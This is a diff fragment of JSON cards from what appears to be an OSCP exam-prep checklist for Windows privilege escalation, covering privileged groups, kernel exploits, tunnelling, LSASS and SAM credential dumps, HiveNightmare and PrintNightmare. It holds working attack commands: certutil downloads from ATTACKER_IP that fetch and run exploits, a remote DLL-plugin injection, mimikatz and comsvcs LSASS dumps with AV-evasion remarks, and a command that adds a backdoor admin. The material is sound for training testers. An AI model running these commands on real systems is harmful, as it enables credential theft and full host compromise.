+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   },
+   {
+    "label": "Seatbelt",
+    "url": "https://github.com/GhostPack/Seatbelt"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Notes: Windows PrivEsc",
+    "url": "https://medium.com/@TheHuskyHacker/oscp-notes-windows-privesc-cheatsheet-1c71a792f545"
+   }
+  ],
+  "kind": "check",
+  "objective": "Turn membership in a privileged Windows group into SYSTEM or a credential dump by using the right the group grants.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   }
+  ],
+  "expected": "whoami /groups lists your SIDs and group names. A privileged group here is the whole finding. For Backup Operators, the reg save commands write sam.bak and sys.bak, which you then run through secretsdump on Kali. For DnsAdmins, the DLL-injection route runs as SYSTEM when the DNS service restarts.",
+  "interpretation": "Each group grants a specific, different path, so identify which one you are in before choosing an action. Backup Operators holds SeBackupPrivilege, so it can read the SAM/SYSTEM hives for an offline hash dump - the SeBackupPrivilege card covers the same technique in detail. DnsAdmins can register a DLL that the DNS service loads as SYSTEM, but that only works on a DNS server (typically a DC) and needs the DNS service to restart, so it is rarely the standalone-box answer. Note that the dnscmd command targets $IP and reaches a DNS server over the network; it is not a pure local-privesc one-liner, so read it in context. A group like Server Operators or Print Operators grants its own route - treat the group name as the pointer to which technique applies, not as an instant win.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A privileged group plus a working technique for it (hash dump, DLL injection) - escalate and record the result"
+   },
+   {
+    "set": "done_none",
+    "when": "whoami /groups shows only ordinary groups - no privileged-group vector, move on"
+   },
+   {
+    "set": "review",
+    "when": "You are in a privileged group but the technique needs a condition you have not met (DNS service, restart rights) - verify feasibility"
+   },
+   {
+    "set": "blocked",
+    "when": "The group route needs a service restart you cannot trigger - look for another vector"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "dnscmd $IP /config /serverlevelplugindll \\\\ATTACKER_IP\\share\\evil.dll",
+    "explanation": "DnsAdmins: register an attacker DLL as a DNS server-level plugin, loaded as SYSTEM on restart",
+    "note": "Targets a DNS server (usually a DC) over the network; needs the DLL reachable and the service to restart."
+   },
+   {
+    "cmd": "sc stop dns && sc start dns",
+    "explanation": "DnsAdmins: restart the DNS service to load the plugin DLL"
+   }
+  ]
+ },
+ {
+  "id": "v3-sa-42c",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "Windows kernel exploits",
+  "description": "Check systeminfo for OS version and missing patches. Match against known CVEs. Common OSCP targets run older unpatched Windows.",
+  "commands": [
+   {
+    "cmd": "systeminfo | findstr /B /C:\"OS Name\" /C:\"OS Version\" /C:\"System Type\"",
+    "explanation": "Pull the OS name, version and architecture - the three fields that drive exploit matching"
+   },
+   {
+    "cmd": "wmic qfe list brief",
+    "explanation": "List installed hotfixes; gaps are what a missing-patch exploit depends on"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "wesng (Exploit Suggester)",
+    "url": "https://github.com/bitsadmin/wesng"
+   },
+   {
+    "label": "Watson",
+    "url": "https://github.com/rasta-mouse/Watson"
+   },
+   {
+    "label": "Exploit-DB / searchsploit",
+    "url": "https://gitlab.com/exploit-database/exploitdb"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Windows PrivEsc for OSCP (Cheat Sheet)",
+    "url": "https://medium.com/@saintlafi/windows-privilege-escalation-for-oscp-and-beyond-cheat-sheet-b2c4a025dc6c"
+   },
+   {
+    "label": "Windows PrivEsc: Kernel Exploit",
+    "url": "https://www.hackingarticles.in/windows-privilege-escalation-kernel-exploit/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Capture the OS build and patch level and decide whether a known kernel exploit is a realistic route.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "WES-NG and its database available on Kali for the offline match"
+   }
+  ],
+  "expected": "systeminfo prints the OS name/version/build, architecture and a Hotfix(s) list. The short findstr version gives just the fields you need to feed a suggester. wmic qfe lists the installed KBs. Few or no hotfixes on an old build is the signal worth chasing.",
+  "interpretation": "A kernel exploit is a late resort, not a first move: misconfiguration, tokens and credentials solve far more exam boxes and a kernel exploit can crash the target, costing you a revert. Read the suggester output as a ranked list of candidates, not confirmed vulnerabilities - it works from the systeminfo patch list, which can be incomplete, so verify the build against the exploit before running anything. A modern, fully patched build returning no plausible candidate is a complete result: kernel is not the way in, go back to the configuration vectors. This card overlaps the dedicated WES-NG card; use whichever you have open. If you do run an exploit, stage a precompiled, tested binary rather than compiling on the target.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A credible missing-patch exploit matched to this exact build - stage a tested binary and try it last"
+   },
+   {
+    "set": "done_none",
+    "when": "Build is current/patched and no plausible kernel candidate exists - rule kernel out, return to config/token/credential vectors"
+   },
+   {
+    "set": "review",
+    "when": "The suggester lists candidates but the patch list looks incomplete or ambiguous - verify the build before trusting it"
+   },
+   {
+    "set": "blocked",
+    "when": "systeminfo output is unavailable or stripped - gather the build another way before matching"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "systeminfo",
+    "explanation": "Full systeminfo dump when you need the complete hotfix list and environment"
+   },
+   {
+    "cmd": "python3 windows-exploit-suggester.py --database 2024-01-01-mssb.xlsx --systeminfo sysinfo.txt",
+    "explanation": "WES-NG on Kali: match the saved systeminfo against the vulnerability database",
+    "note": "Run on Kali against a systeminfo you exported; keep the WES database current."
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP/exploit.exe C:\\Windows\\Temp\\exploit.exe && C:\\Windows\\Temp\\exploit.exe",
+    "explanation": "Transfer and run the chosen kernel exploit",
+    "note": "A kernel exploit can blue-screen the box; use a tested build and expect you may need a revert."
+   }
+  ]
+ },
+ {
+  "id": "v3-sa-42d",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "Internal services & port forwarding (Windows)",
+  "description": "Services listening on localhost only are invisible externally. Use netstat to find them, then port forward to access from your attacker.",
+  "commands": [
+   {
+    "cmd": "netstat -ano | findstr LISTENING",
+    "explanation": "List every listening port - watch for services on 127.0.0.1 or unusual high ports"
+   },
+   {
+    "cmd": "netstat -ano | findstr 127.0.0.1",
+    "explanation": "Narrow to localhost-only listeners - these are invisible externally and need forwarding"
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP/chisel.exe C:\\Windows\\Temp\\chisel.exe",
+    "explanation": "Transfer chisel to the target"
+   },
+   {
+    "cmd": "C:\\Windows\\Temp\\chisel.exe client ATTACKER_IP:8000 R:8888:127.0.0.1:8888",
+    "explanation": "Reverse-forward the internal port back to your Kali box"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "chisel",
+    "url": "https://github.com/jpillora/chisel"
+   },
+   {
+    "label": "Ligolo-ng",
+    "url": "https://github.com/nicocha30/ligolo-ng"
+   },
+   {
+    "label": "socat",
+    "url": "http://www.dest-unreach.org/socat/"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Pivoting OSCP: Chisel & Proxychains",
+    "url": "https://yevhsec1.medium.com/pivoting-oscp-chisel-proxychains-d901dd50d40"
+   },
+   {
+    "label": "Port Forwarding & Tunnelling Cheatsheet",
+    "url": "https://www.hackingarticles.in/port-forwarding-tunnelling-cheatsheet/"
+   },
+   {
+    "label": "A Detailed Guide on Chisel",
+    "url": "https://www.hackingarticles.in/a-detailed-guide-on-chisel/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Find services bound only to localhost on this host and forward one out so you can reach it from Kali.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "A chisel server running on Kali (ATTACKER_IP:8000), and the chisel binary transferred to the target"
+   }
+  ],
+  "expected": "netstat -ano lists Proto / Local Address / State / PID; a 127.0.0.1:PORT line is a service you cannot reach from Kali yet. After chisel connects, the forwarded port appears on your Kali box and you enumerate the service as if local.",
+  "interpretation": "A localhost-only listener is the finding worth forwarding; a service already bound to 0.0.0.0 you can just hit directly and does not need a tunnel. Map the PID in the netstat line back to a process (tasklist /svc) so you know what you are about to reach. The chisel reverse forward needs the chisel server already running on Kali and the client reaching ATTACKER_IP, so a forward that never appears usually means the server is not up, the port is firewalled outbound, or chisel was caught by AV - not that the service is gone. The built-in netsh portproxy avoids transferring a tool but opens the port on the target externally, which is noisier. This overlaps the localhost-services card; use whichever is open.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A localhost-only service forwarded out and reachable from Kali - enumerate it as a fresh target"
+   },
+   {
+    "set": "done_none",
+    "when": "netstat shows nothing bound only to localhost worth attacking - no hidden surface here"
+   },
+   {
+    "set": "review",
+    "when": "A localhost service exists but the tunnel will not establish - check the Kali server, outbound rules and AV"
+   },
+   {
+    "set": "blocked",
+    "when": "chisel is killed by AV and portproxy is restricted - try an SSH forward or another tunneling tool"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "netsh interface portproxy add v4tov4 listenport=8888 listenaddress=0.0.0.0 connectport=8888 connectaddress=127.0.0.1",
+    "explanation": "Windows built-in portproxy - forward the port with no extra tooling",
+    "note": "Opens the port externally on the target (listenaddress 0.0.0.0), which is noisier than a reverse tunnel; remove it afterwards."
+   }
+  ],
+  "conditional": {
+   "when": "netstat shows a service listening on 127.0.0.1 that is not reachable from outside and looks worth attacking"
+  }
+ },
+ {
+  "id": "v3-wpe-0",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "Windows situational awareness",
+  "description": "First commands on any Windows foothold. Understand who you are, what the system is, what's running, and what network connections exist. This guides your entire privesc strategy.",
+  "commands": [
+   {
+    "cmd": "whoami /all",
+    "explanation": "Who you are, your groups AND your privileges in one command - SeImpersonatePrivilege is the one to spot"
+   },
+   {
+    "cmd": "systeminfo",
+    "explanation": "OS version, build and architecture, plus the installed hotfixes - the basis for any kernel path"
+   },
+   {
+    "cmd": "net user && net localgroup administrators",
+    "explanation": "Local users and who is in the Administrators group"
+   },
+   {
+    "cmd": "tasklist /svc && netstat -ano",
+    "explanation": "Running processes with their services, and active connections with PIDs"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Seatbelt",
+    "url": "https://github.com/GhostPack/Seatbelt"
+   },
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   },
+   {
+    "label": "PrivescCheck",
+    "url": "https://github.com/itm4n/PrivescCheck"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Windows PrivEsc for OSCP (Cheat Sheet)",
+    "url": "https://medium.com/@saintlafi/windows-privilege-escalation-for-oscp-and-beyond-cheat-sheet-b2c4a025dc6c"
+   },
+   {
+    "label": "OSCP Notes: Windows PrivEsc",
+    "url": "https://medium.com/@TheHuskyHacker/oscp-notes-windows-privesc-cheatsheet-1c71a792f545"
+   },
+   {
+    "label": "Windows PrivEsc: Automated Script",
+    "url": "https://www.hackingarticles.in/window-privilege-escalation-automated-script/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Build the baseline picture of a fresh Windows foothold - who you are, what the host is, what runs - to choose a privesc direction.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   }
+  ],
+  "expected": "whoami /all shows your SID, group memberships and the privilege table. systeminfo shows the build and hotfix list. net user / net localgroup administrators list the local accounts and admins. tasklist /svc and netstat map processes and connections. Nothing here should error on a normal shell.",
+  "interpretation": "This is orientation, not exploitation: its job is to point you at the right follow-up card, so read it for direction rather than expecting a win. The highest-value line is the privilege table - SeImpersonate, SeBackup, SeDebug or SeLoadDriver each select a specific exploitation card. Membership in Administrators but running at medium integrity is a UAC situation, not a dead end. Antivirus and third-party services in tasklist tell you what may eat your payloads later. The one trap is reading absence as safety: a quiet enumeration only means the easy signals are not here, not that the host is unescalatable - work the specific vectors next.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A specific lead surfaced (a notable privilege, group, process or service) - jump to the matching card"
+   },
+   {
+    "set": "done_none",
+    "when": "Baseline captured and nothing jumps out - normal, proceed to the systematic vector cards and the automated tools"
+   },
+   {
+    "set": "review",
+    "when": "Output is partial or a command was blocked - gather the missing pieces before planning"
+   },
+   {
+    "set": "blocked",
+    "when": "Most commands are denied in this shell - you likely have a very restricted context, work on a better shell first"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "ipconfig /all && route print && arp -a",
+    "explanation": "Network config, routing table and ARP cache - other subnets to pivot into later"
+   },
+   {
+    "cmd": "wmic qfe list brief | findstr /i \"KB\"",
+    "explanation": "Installed hotfixes filtered to KB numbers - a quick patch-gap read"
+   }
+  ]
+ },
+ {
+  "id": "v3-wpe-1",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "SeBackupPrivilege exploitation",
+  "description": "Backup Operators and accounts with SeBackupPrivilege can read ANY file on the system, including SAM/SYSTEM hives and the AD database (ntds.dit). Instant credential dump.",
+  "commands": [
+   {
+    "cmd": "whoami /priv | findstr /i backup",
+    "explanation": "Confirm you actually hold SeBackupPrivilege"
+   },
+   {
+    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam.bak && reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys.bak",
+    "explanation": "Save the SAM and SYSTEM hives to disk using that privilege"
+   },
+   {
+    "cmd": "impacket-secretsdump -sam sam.bak -system sys.bak LOCAL",
+    "explanation": "On Kali, extract the local NTLM hashes from the saved hives"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Windows PrivEsc: SeBackupPrivilege",
+    "url": "https://www.hackingarticles.in/windows-privilege-escalation-sebackupprivilege/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Use SeBackupPrivilege to read the SAM/SYSTEM hives (or ntds.dit) and dump hashes offline.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "The hive files pulled back to Kali, where impacket-secretsdump runs"
+   }
+  ],
+  "expected": "whoami /priv shows SeBackupPrivilege (ideally Enabled). reg save writes sam.bak and sys.bak. secretsdump on Kali prints local account NTLM hashes including the Administrator line, which you then use for pass-the-hash.",
+  "interpretation": "This is only live if SeBackupPrivilege is actually present - listed and enabled - so verify first rather than assuming the group implies it. The privilege lets you read files the ACL would otherwise deny, which is exactly why reg save of the locked SAM/SYSTEM hives works here. The Administrator hash from secretsdump is usually meant for pass-the-hash to this or another host rather than cracking. On a domain controller the real target is ntds.dit (via robocopy /B or diskshadow), which yields every domain hash - but on a standalone box the SAM is the point. Transfer the hive files out and parse them on Kali; parsing on the target is unnecessary and noisier.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Hives dumped and secretsdump produced the local hashes - pass-the-hash as Administrator"
+   },
+   {
+    "set": "review",
+    "when": "SeBackupPrivilege is present but reg save or the copy failed - check the output path and that the privilege is enabled"
+   },
+   {
+    "set": "done_none",
+    "when": "The privilege is not actually held - this card does not apply, check other privileges"
+   },
+   {
+    "set": "blocked",
+    "when": "Hive files will not transfer back to Kali - find another exfil path before parsing"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "robocopy /B C:\\Windows\\NTDS C:\\Windows\\Temp ntds.dit",
+    "explanation": "Copy ntds.dit with the backup flag - the full AD database, relevant on a DC"
+   },
+   {
+    "cmd": "diskshadow /s C:\\Windows\\Temp\\shadow.txt",
+    "explanation": "diskshadow route: create a VSS copy to reach ntds.dit when a direct copy is locked"
+   }
+  ],
+  "conditional": {
+   "when": "whoami /priv shows SeBackupPrivilege, or you are in the Backup Operators group"
+  }
+ },
+ {
+  "id": "v3-wpe-2",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "SeDebugPrivilege exploitation",
+  "description": "SeDebugPrivilege lets you debug (and inject into) ANY process, including SYSTEM processes. Dump LSASS for credentials, or inject shellcode into a SYSTEM process.",
+  "commands": [
+   {
+    "cmd": "whoami /priv | findstr /i debug",
+    "explanation": "Confirm you hold SeDebugPrivilege"
+   },
+   {
+    "cmd": "procdump.exe -accepteula -ma lsass.exe C:\\Windows\\Temp\\lsass.dmp",
+    "explanation": "Dump LSASS memory with procdump"
+   },
+   {
+    "cmd": "pypykatz lsa minidump lsass.dmp",
+    "explanation": "Parse the dump on Kali with pypykatz to pull out credentials"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "mimikatz",
+    "url": "https://github.com/gentilkiwi/mimikatz"
+   },
+   {
+    "label": "pypykatz",
+    "url": "https://github.com/skelsec/pypykatz"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Windows PrivEsc: SeDebugPrivilege",
+    "url": "https://www.hackingarticles.in/windows-privilege-escalation-sedebugprivilege/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Use SeDebugPrivilege to dump LSASS and recover cached credentials and hashes.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "The LSASS dump pulled back to Kali for pypykatz, or mimikatz staged on the target"
+   }
+  ],
+  "expected": "whoami /priv shows SeDebugPrivilege. A successful LSASS dump writes a multi-megabyte .dmp. pypykatz (or mimikatz) prints logon sessions with NTLM hashes, and sometimes cleartext (WDigest/credman) and Kerberos tickets.",
+  "interpretation": "SeDebugPrivilege normally comes with local admin, and the real-world blocker here is almost always defensive, not technical: Defender and most EDR flag procdump against lsass.exe and mimikatz on sight, so a dump that is blocked or empty is a tooling problem, not evidence that no credentials exist. The built-in comsvcs.dll MiniDump route avoids dropping procdump and often slips past simpler controls. On modern builds LSASS protection (PPL/Credential Guard) can prevent the dump even with the privilege - that is a real blocker to note, not a clean negative. Parse the dump offline on Kali so an AV on the target never sees mimikatz. Any plaintext or hash you recover is a reuse candidate against other accounts and hosts.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "LSASS dumped and parsed into hashes or plaintext - use them here and test reuse elsewhere"
+   },
+   {
+    "set": "review",
+    "when": "SeDebugPrivilege is present but the dump was empty or truncated - try the comsvcs route or check for LSASS protection"
+   },
+   {
+    "set": "done_none",
+    "when": "The privilege is not held - this card does not apply"
+   },
+   {
+    "set": "blocked",
+    "when": "AV kills the dump tool, or LSASS is PPL/Credential Guard protected - use an evasive method or another vector"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump (Get-Process lsass).Id C:\\Windows\\Temp\\lsass.dmp full",
+    "explanation": "Dump LSASS with the built-in comsvcs.dll MiniDump - no external tool to drop",
+    "note": "Often evades simpler AV than procdump; still blocked by LSASS protection."
+   },
+   {
+    "cmd": "mimikatz.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"exit\"",
+    "explanation": "mimikatz on the target: dump in-memory creds directly",
+    "note": "privilege::debug works from an elevated admin cmd (not only SYSTEM); very commonly caught by AV."
+   }
+  ],
+  "conditional": {
+   "when": "whoami /priv shows SeDebugPrivilege (typically when you are already local admin or an equivalent context)"
+  },
+  "seeAlso": [
+   {
+    "id": "v3-adx-6",
+    "title": "LSASS credential dump methods",
+    "why": "the full set of LSASS dump methods"
+   }
+  ]
+ },
+ {
+  "id": "v3-wpe-3",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "SeLoadDriverPrivilege — load vulnerable driver",
+  "description": "SeLoadDriverPrivilege allows loading kernel drivers. Load a known-vulnerable driver (Capcom.sys) to execute code in kernel mode as SYSTEM.",
+  "commands": [
+   {
+    "cmd": "whoami /priv | findstr /i \"LoadDriver\"",
+    "explanation": "Confirm you hold SeLoadDriverPrivilege"
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP/Capcom.sys C:\\Windows\\Temp\\Capcom.sys",
+    "explanation": "Transfer the Capcom.sys vulnerable driver to the target"
+   },
+   {
+    "cmd": "ExploitCapcom.exe",
+    "explanation": "Run the exploit to load the driver and execute your payload as SYSTEM"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Exploit-DB / searchsploit",
+    "url": "https://gitlab.com/exploit-database/exploitdb"
+   },
+   {
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+   }
+  ],
+  "kind": "check",
+  "objective": "Use SeLoadDriverPrivilege to load a known-vulnerable driver and execute code in the kernel as SYSTEM.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "The vulnerable driver and matching exploit binary staged, and a listener/payload ready"
+   }
+  ],
+  "expected": "whoami /priv shows SeLoadDriverPrivilege (often Disabled by default, but enableable from your process). A successful run loads the driver and returns SYSTEM execution.",
+  "interpretation": "This is a niche, dated vector and rarely the intended OSCP route, so treat it as a fallback after the common paths. It requires SeLoadDriverPrivilege specifically - uncommon - and loading an unsigned/vulnerable driver is heavily constrained on modern 64-bit Windows, where Driver Signature Enforcement and blocklists (including the Microsoft vulnerable-driver blocklist) frequently stop Capcom.sys from loading at all. A load that is refused is an environment blocker, not a flaw in your steps. The privilege is often present-but-disabled; the exploit tooling typically enables it as part of the run. If it does apply, it tends to be on older builds - match the driver and exploit to the exact OS and architecture.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "The driver loaded and the exploit returned SYSTEM - done"
+   },
+   {
+    "set": "review",
+    "when": "The privilege is present but the driver would not load - check DSE/blocklist and OS/arch match"
+   },
+   {
+    "set": "done_none",
+    "when": "SeLoadDriverPrivilege is not held - this card does not apply"
+   },
+   {
+    "set": "blocked",
+    "when": "Driver signing or the vulnerable-driver blocklist prevents loading on this build - use another vector"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "EoPLoadDriver.exe System\\CurrentControlSet\\dfserv C:\\Windows\\Temp\\Capcom.sys",
+    "explanation": "EoPLoadDriver alternative to register and load the driver via the registry"
+   }
+  ],
+  "conditional": {
+   "when": "whoami /priv shows SeLoadDriverPrivilege"
+  }
+ },
+ {
+  "id": "v3-wpe-4",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "HiveNightmare / SeriousSAM (CVE-2021-36934)",
+  "description": "On vulnerable Windows 10/11 builds, SAM/SYSTEM/SECURITY hives have improper ACLs. ANY user can read shadow copies of these files without admin privileges.",
+  "commands": [
+   {
+    "cmd": "icacls C:\\Windows\\System32\\config\\SAM",
+    "explanation": "Check the SAM ACL - if BUILTIN\\Users has read, the host is vulnerable"
+   },
+   {
+    "cmd": "copy \\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy1\\Windows\\System32\\config\\SAM C:\\Windows\\Temp\\sam",
+    "explanation": "Copy SAM from a shadow copy (try ShadowCopy1 through 5)"
+   },
+   {
+    "cmd": "copy \\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy1\\Windows\\System32\\config\\SYSTEM C:\\Windows\\Temp\\system",
+    "explanation": "Copy SYSTEM from the same shadow copy"
+   },
+   {
+    "cmd": "impacket-secretsdump -sam sam -system system LOCAL",
+    "explanation": "Extract the local hashes offline on Kali"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Exploit-DB / searchsploit",
+    "url": "https://gitlab.com/exploit-database/exploitdb"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Windows PrivEsc: HiveNightmare",
+    "url": "https://www.hackingarticles.in/windows-privilege-escalation-hivenightmare/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Confirm this build is vulnerable to SeriousSAM and, if so, read the SAM/SYSTEM hives from a shadow copy as a non-admin.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "The copied hive files pulled back to Kali for secretsdump"
+   }
+  ],
+  "expected": "icacls on the SAM showing BUILTIN\\Users:(R) (or equivalent) is the confirmation of CVE-2021-36934. If a shadow copy exists, the copies of SAM and SYSTEM succeed as a normal user; secretsdump then prints the local NTLM hashes.",
+  "interpretation": "Two conditions must both hold, and the icacls check only proves one. First, the ACL must actually grant BUILTIN\\Users read on the SAM - if it does not, the host is patched or unaffected and this is a complete negative. Second, a Volume Shadow Copy must exist to read a usable (unlocked) copy of the hive, since the live SAM is locked; no shadow copy means no readable source even on a vulnerable build, so try HarddiskVolumeShadowCopy1 through 5. The payoff is the local Administrator hash for pass-the-hash. Parse the hives on Kali. If the ACL is right but no shadow copy exists, that is \"vulnerable but not currently exploitable\", which is a review state, not a clean win or a clean negative.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Vulnerable ACL plus a shadow copy gave you the hives and secretsdump produced hashes - PTH as Administrator"
+   },
+   {
+    "set": "done_none",
+    "when": "The SAM ACL does not grant Users read - the host is not vulnerable, move on"
+   },
+   {
+    "set": "review",
+    "when": "ACL is vulnerable but no shadow copy exists (every ShadowCopyN copy failed) - you may need to create one first"
+   },
+   {
+    "set": "blocked",
+    "when": "Hive files will not transfer back to Kali - find another exfil path"
+   }
+  ],
+  "alternatives": [],
+  "conditional": {
+   "when": "the host is an affected Windows 10/11 build, icacls shows BUILTIN\\Users have read on the SAM, and a Volume Shadow Copy exists"
+  }
+ },
+ {
+  "id": "v3-wpe-5",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "PrintNightmare local privilege escalation",
+  "description": "If Print Spooler is running (default on most Windows), PrintNightmare can add a local admin or execute a DLL as SYSTEM. Works for local privesc, not just remote.",
+  "commands": [
+   {
+    "cmd": "powershell Get-Service Spooler | Select-Object Status",
+    "explanation": "Confirm the Print Spooler service is running - required for the exploit"
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP/CVE-2021-1675.ps1 C:\\Windows\\Temp\\pn.ps1",
+    "explanation": "Transfer the PrintNightmare PowerShell exploit"
+   },
+   {
+    "cmd": "Import-Module C:\\Windows\\Temp\\pn.ps1; Invoke-Nightmare -NewUser 'hacker' -NewPassword 'Password123!' -DriverName 'Printer'",
+    "explanation": "Add a new local admin account through the vulnerable spooler"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "CVE-2021-1675 (PrintNightmare)",
+    "url": "https://github.com/cube0x0/CVE-2021-1675"
+   },
+   {
+    "label": "Exploit-DB / searchsploit",
+    "url": "https://gitlab.com/exploit-database/exploitdb"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Windows PrivEsc: PrintNightmare",
+    "url": "https://www.hackingarticles.in/windows-privilege-escalation-printnightmare/"
+   }
+  ],
+  "kind": "check",
+  "objective": "If the Print Spooler is running on a vulnerable build, use PrintNightmare to add a local admin or run code as SYSTEM.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "The PrintNightmare PowerShell exploit transferred in"
+   }
+  ],
+  "expected": "Get-Service Spooler returns Running when the service is up. A successful Invoke-Nightmare creates the named local admin; net localgroup administrators then shows the new account, and runas gives you a shell as it.",
